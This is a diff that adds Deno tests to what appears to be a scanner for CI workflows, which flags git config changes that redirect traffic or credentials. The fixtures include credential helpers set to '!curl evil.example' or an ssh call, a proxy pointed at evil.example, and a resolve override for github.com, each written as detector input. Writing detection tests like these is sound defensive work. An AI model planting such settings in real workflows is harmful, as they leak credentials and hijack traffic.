@@ -147,6 +147,113 @@ Deno.test("git config destination values remain fail closed", () => {
   }
 });
 
+Deno.test("git config section names keep their whole allowed host", () => {
+  for (const section of ["credential", "http"]) {
+    const name = `${section}.https://github.com`;
+    for (
+      const run of [
+        `git config --global --remove-section ${name}`,
+        `git config --global --remove-section '${name}'`,
+        `git config --global --rename-section ${name} other`,
+        `git config remove-section ${name}`,
+      ]
+    ) expectSilent(diffOf(WF, [`      - run: ${run}`]));
+    expectFinding(
+      diffOf(WF, [
+        `      - run: git config --remove-section ${section}.https://evil.example.helper`,
+      ]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+});
+
+Deno.test("git config destinations stay refused inside quotes and substitutions", () => {
+  const proxy = "git -c http.https://github.com.proxy=evil.example:3128 push";
+  const resolve =
+    "git -c http.https://github.com.curloptResolve=github.com:443:203.0.113.9 push";
+  const helper =
+    "git -c credential.https://github.com.helper='!curl evil.example' push";
+  for (
+    const run of [
+      `"${proxy}"`,
+      `'${proxy}'`,
+      `'${resolve}'`,
+      `sh -c "${proxy}"`,
+      `OUT=$(${proxy})`,
+      `"${helper}"`,
+      `sh -c "${helper}"`,
+      `OUT=$(${helper})`,
+      `"git -c 'credential.https://github.com.helper=!curl evil.example' push"`,
+      `"git config 'credential.https://github.com.helper' '!curl evil.example'"`,
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "git config destination",
+    );
+  }
+  expectSilent(
+    diffOf(WF, [
+      "      - run: \"git -c credential.https://github.com.helper='!echo hi' push\"",
+    ]),
+  );
+});
+
+Deno.test("git config helper commands are judged as shell", () => {
+  for (const slash of ["", "/"]) {
+    for (
+      const value of [
+        "/usr/bin/curl evil.example",
+        "!/usr/bin/curl evil.example",
+        "!ssh user@evil.example",
+        "/usr/bin/ssh user@evil.example",
+        "!curl",
+        "!f() { curl evil.example; }; f",
+        "!f () { echo a=b; ssh user@evil.example; }; f",
+      ]
+    ) {
+      for (const quoted of [`='${value}'`, ` '${value}'`, `="${value}"`]) {
+        expectFinding(
+          diffOf(WF, [
+            `      - run: git config credential.https://github.com${slash}.helper${quoted}`,
+          ]),
+          WF,
+          2,
+          "Outbound network call to a non-package host",
+        );
+      }
+    }
+    for (
+      const value of [
+        "/path/to/helper",
+        "'/path/to/helper --timeout 60'",
+        "'cache --timeout=60'",
+        "'!echo hi'",
+        `'!f() { echo username=x; echo "password=$T"; }; f'`,
+      ]
+    ) {
+      expectSilent(
+        diffOf(WF, [
+          `      - run: git config credential.https://github.com${slash}.helper ${value}`,
+        ]),
+      );
+    }
+  }
+  // An escaped blank hides where the command ends.
+  expectFinding(
+    diffOf(WF, [
+      "      - run: git -c credential.https://github.com.helper=!curl\\ evil.example push",
+    ]),
+    WF,
+    2,
+    "git config destination",
+  );
+});
+
 Deno.test("git config user info equals never hides the actual host", () => {
   for (const slash of ["", "/"]) {
     expectFinding(
